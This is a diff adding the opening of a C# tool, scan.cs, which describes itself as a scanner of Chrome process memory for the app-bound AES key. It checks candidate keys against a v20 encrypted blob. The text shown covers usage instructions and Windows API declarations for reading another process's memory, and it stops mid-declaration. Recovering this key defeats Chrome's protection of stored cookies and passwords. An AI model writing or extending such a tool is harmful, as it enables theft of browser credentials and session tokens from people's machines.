@@ -1,0 +1,41 @@
+// scan.cs - read-only Chrome process memory scanner for the 32-byte app-bound AES key.
+// Verifies candidate keys against a known v20 blob (AES-256-GCM tag) via bcrypt.dll.
+// C# 5 compatible. Usage:
+//   scan.exe selftest <keyhex> <blobhexfile>
+//   scan.exe bench <blobhexfile> [iters]
+//   scan.exe list <pid>
+//   scan.exe scan <pid> <blobhexfile> <outkeyfile> [step] [maxSeconds] [skipMB] [protFilter] [typeFilter]
+// protFilter: 1=RW only, 2=RW+RO ; typeFilter: 0=any, 1=MEM_PRIVATE only
+using System;
+using System.Collections.Generic;
+using System.Diagnostics;
+using System.IO;
+using System.Runtime.InteropServices;
+using System.Text;
+using System.Threading;
+using System.Threading.Tasks;
+
+class Scan
+{
+    [DllImport("kernel32.dll", SetLastError = true)]
+    static extern IntPtr OpenProcess(uint dwDesiredAccess, bool bInheritHandle, int dwProcessId);
+    [DllImport("kernel32.dll", SetLastError = true)]
+    static extern bool CloseHandle(IntPtr hObject);
+    [DllImport("kernel32.dll", SetLastError = true)]
+    static extern bool ReadProcessMemory(IntPtr hProcess, IntPtr lpBaseAddress, byte[] lpBuffer, IntPtr nSize, out IntPtr lpNumberOfBytesRead);
+    [StructLayout(LayoutKind.Sequential)]
+    struct MEMORY_BASIC_INFORMATION
+    {
+        public IntPtr BaseAddress;
+        public IntPtr AllocationBase;
+        public uint AllocationProtect;
+        public IntPtr RegionSize;
+        public uint State;
+        public uint Protect;
+        public uint Type;
+    }
+    [DllImport("kernel32.dll", SetLastError = true)]
+    static extern IntPtr VirtualQueryEx(IntPtr hProcess, IntPtr lpAddress, out MEMORY_BASIC_INFORMATION lpBuffer, IntPtr dwLength);
+
+    [DllImport("bcrypt.dll")]
+    static extern uint BCryptOpenAlgorithmProvider(out IntPtr phAlgorithm, [MarshalAs(UnmanagedType.LPWStr)] string pszAlgId, [MarshalAs(UnmanagedType.L
